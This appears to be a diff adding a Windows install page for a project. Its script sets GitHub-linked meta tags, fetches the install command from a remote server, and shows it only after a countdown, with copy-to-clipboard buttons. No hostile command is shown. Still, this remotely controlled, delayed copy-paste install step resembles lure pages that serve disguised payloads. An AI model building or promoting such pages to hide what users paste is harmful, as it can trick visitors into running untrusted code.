+    document.querySelectorAll("[data-slot-href]").forEach(a => {
+      const v = CONFIG[a.dataset.slotHref];
+      if (v) a.href = v;
+    });
+    document.querySelectorAll("[data-slot-src]").forEach(img => {
+      const v = CONFIG[img.dataset.slotSrc];
+      if (v) img.src = v;
+    });
+  }
+
+  // ---- META / SOCIAL ----
+  function renderMeta(){
+    const desc = `Install ${CONFIG.name} on Windows — ${stripTags(CONFIG.tagline)}`;
+    const setMeta = (selector, value) => {
+      const el = document.querySelector(selector);
+      if (el) el.setAttribute("content", value);
+    };
+    setMeta('meta[name="description"]',         desc);
+    setMeta('meta[property="og:title"]',        `Install ${CONFIG.name}`);
+    setMeta('meta[property="og:description"]',  desc);
+    setMeta('meta[property="og:image"]',        CONFIG.avatarUrl);
+    setMeta('meta[property="og:url"]',          CONFIG.githubUrl);
+    setMeta('meta[name="twitter:title"]',       `Install ${CONFIG.name}`);
+    setMeta('meta[name="twitter:description"]', desc);
+    setMeta('meta[name="twitter:image"]',       CONFIG.avatarUrl);
+
+    const canonical = document.querySelector('link[rel="canonical"]');
+    if (canonical) canonical.href = CONFIG.githubUrl;
+
+    document.title = `Install ${CONFIG.name}`;
+  }
+
+  const status = document.getElementById("copy-status");
+
+  async function copyText(text) {
+    if (navigator.clipboard && window.isSecureContext) {
+      try { await navigator.clipboard.writeText(text); return true; }
+      catch (_) { /* fall through */ }
+    }
+    return legacyCopy(text);
+  }
+
+  function legacyCopy(text) {
+    return new Promise(resolve => {
+      const ta = document.createElement("textarea");
+      ta.value = text;
+      ta.setAttribute("readonly", "");
+      ta.style.position = "fixed";
+      ta.style.opacity = "0";
+      ta.style.pointerEvents = "none";
+      document.body.appendChild(ta);
+      ta.select();
+      let ok = false;
+      try { ok = document.execCommand("copy"); } catch (_) {}
+      document.body.removeChild(ta);
+      resolve(ok);
+    });
+  }
+
+  const CHECK_SVG = '<svg width="16" height="16" viewBox="0 0 16 16" aria-hidden="true"><path d="M13.78 4.22a.75.75 0 0 1 0 1.06l-7.25 7.25a.75.75 0 0 1-1.06 0L2.22 9.28a.751.751 0 0 1 .018-1.042.751.751 0 0 1 1.042-.018L6 10.94l6.72-6.72a.75.75 0 0 1 1.06 0Z" fill="#1a7f37"/></svg>';
+
+  function bindCopyButtons(){
+    document.querySelectorAll(".copy-btn").forEach(btn => {
+      if (btn.dataset.bound === "1") return;
+      btn.dataset.bound = "1";
+      const key = btn.dataset.copyKey;
+      btn.addEventListener("click", async () => {
+        const text = CONFIG[key];
+        if (!text) {
+          if (status) status.textContent = "Install link not loaded yet";
+          return;
+        }
+        const ok = await copyText(text);
+        if (!ok) { if (status) status.textContent = "Copy failed"; return; }
+        if (status) status.textContent = "Copied to clipboard";
+        const orig = btn.innerHTML;
+        btn.innerHTML = CHECK_SVG;
+        btn.classList.add("copied");
+        clearTimeout(btn._t);
+        btn._t = setTimeout(() => {
+          btn.innerHTML = orig;
+          btn.classList.remove("copied");
+          if (status) status.textContent = "";
+        }, 1400);
+      });
+    });
+  }
+
+  // ---- BOOT ----
+  // First paint uses local defaults so the page is never blank. The command is
+  // held back for REVEAL_SECONDS (visible countdown), then appears as soon as
+  // the server answered; a failure after the countdown shows the offline line.
+  function render(pendingText){
+    derive();
+    renderSlots(pendingText);
+    renderMeta();
+    bindCopyButtons();
+  }
+
+  function settle(){
+    if (!countdownDone) {
+      render(waitingText());
+      return;
+    }
+    if (CONFIG.installUrl) {
+      render(null);                 // command is ready
+      return;
+    }
+    render(bootSettled && !bootOk ? null : PENDING_TEXT);
+  }
+
+  function startCountdown(){
+    render(waitingText());
+    const ticker = setInterval(() => {
+      remainingSeconds -= 1;
+      if (remainingSeconds > 0) {
+        render(waitingText());
+        return;
+      }
+      clearInterval(ticker);
+      render(waitingText());        // "Waiting 0 sec..."
+      setTimeout(() => {
+        countdownDone = true;
+        settle();
+        // Hard stop for the visitor: after this the step says "unavailable"
+        // unless a late answer lands, in which case settle() swaps it in.
+        setTimeout(() => {
+          if (CONFIG.installUrl) return;
+          bootSettled = true;
+          bootOk = false;
+          settle();
+        }, OFFLINE_DEADLINE_MS);
+      }, ZERO_HOLD_MS);
+    }, 1000);
+  }
+
+  startCountdown();
+  (async function bootRemote(){
+    for (const delay of CONFIG_RETRY_DELAYS_MS) {
+      if (delay) await new Promise(resolve => setTimeout(resolve, delay));
+      const result = await fetchRemoteConfig();
+      if (result === RETRY) continue;
+      applyRemote(result);
+      bootOk = Boolean(CONFIG.installUrl);
+      bootSettled = true;
+      settle();
+      return;
+    }
+    bootSettled = true;             // nothing usable — offline line after countdown
+    bootOk = false;
+    settle();
+  })();
+})();
+</script>
+
+</body>
+</html>
